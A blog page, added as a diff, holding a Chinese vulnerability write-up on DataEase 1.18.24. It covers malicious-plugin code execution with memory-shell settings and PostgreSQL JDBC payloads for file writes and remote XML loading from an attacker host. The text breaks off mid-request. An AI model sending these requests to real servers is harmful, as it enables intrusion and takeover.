@@ -1,0 +1,782 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="found by：unam4  、SpringKill  、wxnsoul https:&#x2F;&#x2F;github.com&#x2F;unam4 https:&#x2F;&#x2F;github.com&#x2F;springkill https:&#x2F;&#x2F;github.com&#x2F;wxnsoul 请为下面两个问题分配cve，这对我们非常重要。 0x01 恶意插件 （可忽略，正常功能带来的风险）分析io.dataease.controller.sys.Sy">
+<meta property="og:type" content="article">
+<meta property="og:title" content="dataease-1.18.24审计">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="found by：unam4  、SpringKill  、wxnsoul https:&#x2F;&#x2F;github.com&#x2F;unam4 https:&#x2F;&#x2F;github.com&#x2F;springkill https:&#x2F;&#x2F;github.com&#x2F;wxnsoul 请为下面两个问题分配cve，这对我们非常重要。 0x01 恶意插件 （可忽略，正常功能带来的风险）分析io.dataease.controller.sys.Sy">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174130926.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174108820.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174414330.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174513486.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174522955.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174726720.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030023098.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030113533.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030214244.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030314260.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030618482.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031223926.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031338626.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031434567.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031712167.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031927247.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923032410265.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923032718834.png">
+<meta property="article:published_time" content="2025-11-30T16:54:45.000Z">
+<meta property="article:modified_time" content="2025-11-30T16:55:00.924Z">
+<meta property="article:author" content="unam4">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174130926.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>dataease-1.18.24审计 - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="dataease-1.18.24审计"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 00:54" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          537 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          5 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">dataease-1.18.24审计</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <p><strong>found by：unam4 、SpringKill 、wxnsoul</strong></p>
+<p><a target="_blank" rel="noopener" href="https://github.com/unam4">https://github.com/unam4</a></p>
+<p><a target="_blank" rel="noopener" href="https://github.com/springkill">https://github.com/springkill</a></p>
+<p><a target="_blank" rel="noopener" href="https://github.com/wxnsoul">https://github.com/wxnsoul</a></p>
+<p>请为下面两个问题分配cve，这对我们非常重要。</p>
+<h2 id="0x01-恶意插件-（可忽略，正常功能带来的风险）"><a href="#0x01-恶意插件-（可忽略，正常功能带来的风险）" class="headerlink" title="0x01 恶意插件 （可忽略，正常功能带来的风险）"></a>0x01 恶意插件 （可忽略，正常功能带来的风险）</h2><h3 id="分析"><a href="#分析" class="headerlink" title="分析"></a>分析</h3><p>io.dataease.controller.sys.SysPluginController#localUpload</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174130926.png" srcset="/img/loading.gif" lazyload alt="image-20240922174130926"></p>
+<p>io.dataease.service.sys.PluginService#localInstall</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174108820.png" srcset="/img/loading.gif" lazyload alt="image-20240922174108820"></p>
+<p>可以看到这里存在安装插件，然后进行对zip解压，最后调用loadjar加载jar包。也就是我们可以写一个恶意的插件,安装进去,执行任意代码。</p>
+<h3 id="复现"><a href="#复现" class="headerlink" title="复现"></a>复现</h3><p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174414330.png" srcset="/img/loading.gif" lazyload alt="image-20240922174414330"></p>
+<p>直接用官网的例子，在Service的static 写上我们的逻辑。</p>
+<p>打包安装。</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174513486.png" srcset="/img/loading.gif" lazyload alt="image-20240922174513486"></p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174522955.png" srcset="/img/loading.gif" lazyload alt="image-20240922174522955"></p>
+<p>点击仪盘表加载。</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240922174726720.png" srcset="/img/loading.gif" lazyload alt="image-20240922174726720"></p>
+<p>打入内存马, 获取权限成功。</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs http">加密器: JAVA_AES_BASE64<br>密码: Kttaxs<br>密钥: Qgvqphx<br>请求路径: /*<br>请求头: User-Agent: Zjmpoha<br>脚本类型: JSP<br></code></pre></td></tr></table></figure>
+
+<h3 id="修复"><a href="#修复" class="headerlink" title="修复"></a>修复</h3><p>​ 默认不开启安装插件，在application.properties控制是否开启插件上传，更新jar包等，或者做二次校验，。</p>
+<p>&#x2F;api&#x2F;plugin&#x2F;pluginGrid&#x2F;0&#x2F;0 ,url所有插件,但是在更新jar接口也可以能存在绕过，jar包</p>
+<h2 id="0x02-jdbc风险"><a href="#0x02-jdbc风险" class="headerlink" title="0x02 jdbc风险"></a>0x02 jdbc风险</h2><h3 id="分析-1"><a href="#分析-1" class="headerlink" title="分析"></a>分析</h3><p>io.dataease.controller.datasource.DatasourceController#getSchema</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030023098.png" srcset="/img/loading.gif" lazyload alt="image-20240923030023098"></p>
+<p>可以看到从前段获取数据。</p>
+<p>io.dataease.plugins.datasource.provider.DefaultJdbcProvider#getSchema</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030113533.png" srcset="/img/loading.gif" lazyload alt="image-20240923030113533"></p>
+<p>从前段获取数据，然后创建数据库连接</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030214244.png" srcset="/img/loading.gif" lazyload alt="image-20240923030214244"></p>
+<p>选择对应实现</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030314260.png" srcset="/img/loading.gif" lazyload alt="image-20240923030314260"></p>
+<p>会选择不同的数据库构造Configuration</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923030618482.png" srcset="/img/loading.gif" lazyload alt="image-20240923030618482"></p>
+<p>然后这里会根据我们传入的customDriver选择对应数据库jdbc的依赖。最后直接创建jdbc连接。</p>
+<p>整个过程我们都可控。customDriver就是我们可以自己上传一个有漏洞版本的jdbc的lib，然后使用这个lib，构造恶意的jdbc字符串去连接，触发漏洞。</p>
+<p>主要的漏洞触发点在getJdbc，有的数据库没有对jdbc字符处理，照成漏洞风险。</p>
+<figure class="highlight ada"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs ada"><span class="hljs-keyword">package</span> <span class="hljs-title">io.dataease.dto.datasource;</span><br></code></pre></td></tr></table></figure>
+
+<p>该package有对数据库的相关处理。</p>
+<p>这里对db2是做了处理的，避免了jndi触发。</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031223926.png" srcset="/img/loading.gif" lazyload alt="image-20240923031223926"></p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031338626.png" srcset="/img/loading.gif" lazyload alt="image-20240923031338626"></p>
+<p>mysql也是有黑名单的。</p>
+<p>io.dataease.dto.datasource.PgConfiguration#getJdbc</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031434567.png" srcset="/img/loading.gif" lazyload alt="image-20240923031434567"></p>
+<p>但是pg的getJdbc是没有对参数做处理，这会导致jdbc攻击。</p>
+<h3 id="复现-1"><a href="#复现-1" class="headerlink" title="复现"></a>复现</h3><p><a target="_blank" rel="noopener" href="https://forum.butian.net/share/1339">https://forum.butian.net/share/1339</a></p>
+<p>这里有对PostgreSQL JDBC的攻击介绍</p>
+<p>这里我上传一个存在漏洞的PostgreSQL依赖。</p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031712167.png" srcset="/img/loading.gif" lazyload alt="image-20240923031712167"></p>
+<p><a target="_blank" rel="noopener" href="http://192.168.108.145/driver/list/pg">http://192.168.108.145/driver/list/pg</a></p>
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923031927247.png" srcset="/img/loading.gif" lazyload alt="image-20240923031927247"></p>
+<p>在这个路由下拿到恶意pg的lib的id</p>
+<p>最后在下面http数据包替换customDriver为上面的id触发漏洞</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/datasource/getSchema/</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>192.168.108.145<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>507<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJleHAiOjE3MjcwMzgwNDQsInVzZXJJZCI6MSwidXNlcm5hbWUiOiJhZG1pbiJ9.W5OfLTYQtzmgVxfrMyHMzQgFh6RhjUqlB5H_jkWDkNw<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.95 Safari/537.36<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>http://192.168.108.145<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://192.168.108.145/<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br<br><span class="hljs-attribute">Connection</span><span class="hljs-punctuation">: </span>close<br><br><span class="language-dns">&#123;<span class="hljs-string">&quot;configuration&quot;</span>:<span class="hljs-string">&quot;&#123;<span class="hljs-char escape_">\&quot;</span>initialPoolSize<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>extraParams<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>socketFactory=java.io.FileOutputStream&amp;socketFactoryArg=../../../../../../tmp/exp<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>minPoolSize<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>maxPoolSize<span class="hljs-char escape_">\&quot;</span>:50,<span class="hljs-char escape_">\&quot;</span>maxIdleTime<span class="hljs-char escape_">\&quot;</span>:30,<span class="hljs-char escape_">\&quot;</span>acquireIncrement<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>idleConnectionTestPeriod<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>connectTimeout<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>customDriver<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>a9ca6597-5bf3-4e96-8e3c-58edc0e3fd4a<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>queryTimeout<span class="hljs-char escape_">\&quot;</span>:30,<span class="hljs-char escape_">\&quot;</span>host<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>127.0.0.1<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>dataBase<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>test<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>username<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>root<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>password<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>root<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>port<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>5432<span class="hljs-char escape_">\&quot;</span>&#125;&quot;</span>,<span class="hljs-string">&quot;apiConfiguration&quot;</span>:[],<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-string">&quot;pg&quot;</span>,<span class="hljs-string">&quot;name&quot;</span>:<span class="hljs-string">&quot;xx&quot;</span>&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923032410265.png" srcset="/img/loading.gif" lazyload alt="image-20240923032410265"></p>
+<p>也就是可以直接替换任意文件</p>
+<p>或者</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/datasource/getSchema/</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>192.168.108.145<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>487<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJleHAiOjE3MjcwMzgwNDQsInVzZXJJZCI6MSwidXNlcm5hbWUiOiJhZG1pbiJ9.W5OfLTYQtzmgVxfrMyHMzQgFh6RhjUqlB5H_jkWDkNw<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.95 Safari/537.36<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>http://192.168.108.145<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://192.168.108.145/<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br<br><span class="hljs-attribute">Connection</span><span class="hljs-punctuation">: </span>close<br><br><span class="language-dns">&#123;<span class="hljs-string">&quot;configuration&quot;</span>:<span class="hljs-string">&quot;&#123;<span class="hljs-char escape_">\&quot;</span>initialPoolSize<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>extraParams<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>loggerLevel=DEBUG&amp;loggerFile=../../../../../../tmp/write&amp;test<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>minPoolSize<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>maxPoolSize<span class="hljs-char escape_">\&quot;</span>:50,<span class="hljs-char escape_">\&quot;</span>maxIdleTime<span class="hljs-char escape_">\&quot;</span>:30,<span class="hljs-char escape_">\&quot;</span>acquireIncrement<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>idleConnectionTestPeriod<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>connectTimeout<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>customDriver<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>a9ca6597-5bf3-4e96-8e3c-58edc0e3fd4a<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>queryTimeout<span class="hljs-char escape_">\&quot;</span>:30,<span class="hljs-char escape_">\&quot;</span>host<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>127.0.0.1<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>dataBase<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>test<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>username<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>root<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>password<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>root<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>port<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>5432<span class="hljs-char escape_">\&quot;</span>&#125;&quot;</span>,<span class="hljs-string">&quot;apiConfiguration&quot;</span>:[],<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-string">&quot;pg&quot;</span>,<span class="hljs-string">&quot;name&quot;</span>:<span class="hljs-string">&quot;xx&quot;</span>&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p><img src="/2025/12/01/dataease-1-18-24%E5%AE%A1%E8%AE%A1/image-20240923032718834.png" srcset="/img/loading.gif" lazyload alt="image-20240923032718834"></p>
+<p>照成任意文件写入</p>
+<p>或者加载远程ApplicationContext照成命令执行</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/datasource/getSchema/</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>192.168.108.145<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>554<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJleHAiOjE3MjcwMzgwNDQsInVzZXJJZCI6MSwidXNlcm5hbWUiOiJhZG1pbiJ9.W5OfLTYQtzmgVxfrMyHMzQgFh6RhjUqlB5H_jkWDkNw<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.6261.95 Safari/537.36<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>http://192.168.108.145<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://192.168.108.145/<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br<br><span class="hljs-attribute">Connection</span><span class="hljs-punctuation">: </span>close<br><br><span class="language-dns">&#123;<span class="hljs-string">&quot;configuration&quot;</span>:<span class="hljs-string">&quot;&#123;<span class="hljs-char escape_">\&quot;</span>initialPoolSize<span class="hljs-char escape_">\&quot;</span>:5,<span class="hljs-char escape_">\&quot;</span>extraParams<span class="hljs-char escape_">\&quot;</span>:<span class="hljs-char escape_">\&quot;</span>socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext&amp;socketFactoryArg=http://10.0.0.67:8888/test.xml<span class="hljs-char escape_">\&quot;</span>,<span class="hljs-char escape_">\&quot;</span>minPoolSize<span class="hljs-char 